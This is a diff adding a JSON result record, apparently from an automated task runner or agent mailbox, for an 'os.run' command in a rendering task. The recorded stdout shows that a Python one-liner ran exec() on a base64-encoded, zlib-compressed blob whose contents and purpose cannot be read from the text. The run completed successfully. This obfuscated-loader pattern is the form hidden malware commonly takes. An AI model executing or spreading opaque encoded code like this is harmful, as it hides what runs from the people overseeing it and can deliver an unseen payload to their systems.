@@ -1,0 +1,17 @@
+{
+  "v": 1,
+  "id": "task-20261202-render-v7-001",
+  "replyTo": "task-20261202-render-v7-001",
+  "cmd": "os.run",
+  "ok": true,
+  "at": "2026-12-02T15:07:55.216139+00:00",
+  "result": {
+    "ok": true,
+    "exit_code": 0,
+    "stdout": "$ python -c exec(__import__('zlib').decompress(__import__('base64').b64decode('eNqNkE1PwzAMhu/9FdMu3rS2m6YJUKWeph1AAiTgBEMoS90S1CaRnVQdvx53fB65OPbj1x+x6byjMOF48OQ0Mqdv7GzqOOlL2BbLK2MjZ9dYGbVUhFZlpsmqZsj4aHXWn2e6RWXzzm8gUX8q7pWtDm5Yfqn781wxQ+L+11RYhfTZFVmXKif0rdI4g/0eUljC/JcUAvb7AuaJ7qryCeq689gIzI6j6cUgkaMxMJD2I6shncpCJUwX0n8xhalQXYza1hyG9dlmVHtCxiBeJ6vGbkSapBTWq1PaDC91N+aPsd+sV/4kKJQ82vnT8M71dasaFn9RKw4cFEmBe06o/L15TtHOZPlUKx8i4YuLwcdQPlDENODw6c0TT8aGGdxtISX5v0itdhVKwEHuRU/ZxWpVPP8I7y8fdzKMc6/Ca95gYPOOMzefmHryTXEwstYIsWWcwM3tzU5O+QE7BKyF')).decode())\nRC 0 \nSIZE 34073279\n",
+    "stderr": "",
+    "log": "C:\\projects\\jinus-v1.1.0\\mailbox110\\outbox\\osrun-20261202-183755.log",
+    "duration_ms": 141631,
+    "success": true
+  }
+}
